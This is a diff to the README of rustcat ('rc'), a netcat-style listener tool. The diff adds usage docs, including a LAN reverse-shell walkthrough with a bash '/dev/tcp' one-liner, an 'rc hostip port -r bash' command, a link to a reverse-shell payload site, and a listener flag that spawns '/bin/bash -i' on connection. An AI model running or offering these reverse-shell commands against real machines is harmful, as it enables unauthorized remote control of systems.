@@ -4,13 +4,37 @@ Usage
 rc [FLAGS] [OPTIONS]
 ```
 
-Usage Examples
+Examples:
+------------------------
+### Basic reverse shell on lan
+First, lets start a tcp listener with command history. `rc -lHp 55660`.\
+Then we can start a reverse shell on the host machine, but first we will have to grab our local ip.
+```
+ip addr
+
+Output:
+1: wlp3s0: <stuff>
+    inet 192.168.1.150/24
+```
+For me my local ip is 192.168.1.150\
+Now you may run one of these commands on the host machine, you can also use [any other revshell](https://www.revshells.com).\
+Replace "hostip" with the local ip we got from the command above and set the "port" to anything between 1 - 65535. Tho some ports may already be in use. 
+```
+>> /bin/bash -c 'bash -i >& /dev/tcp/hostip/port 0>&1'
+Or with rustcat
+>> rc hostip port -r bash
+```
+Once you ran that on the host machine, you should have a reverse shell with history.
+
+
+Docs:
 ------------------------
 
 Show the help 
 ```
 rc --help
 ```
+
 
 ### Listen to port 55660 on localhost
 ```
@@ -30,6 +54,18 @@ rc -lHp 55660
 -p : Only specify port, defaults ip to localhost
 -H : Enables command history
 ```
+
+### Listen to port 55660 on localhost with command history & command completion and start a tty on connection recieved:
+```
+rc -lHp 55660 -e "/bin/bash -i"
+```
+```
+-l : Listen Mode
+-p : Only specify port, defaults ip to localhost
+-H : Enables command history
+-e : Execute command when connection recieved
+```
+
 
 ### Listen to port 55660 on localhost udp :
 ```
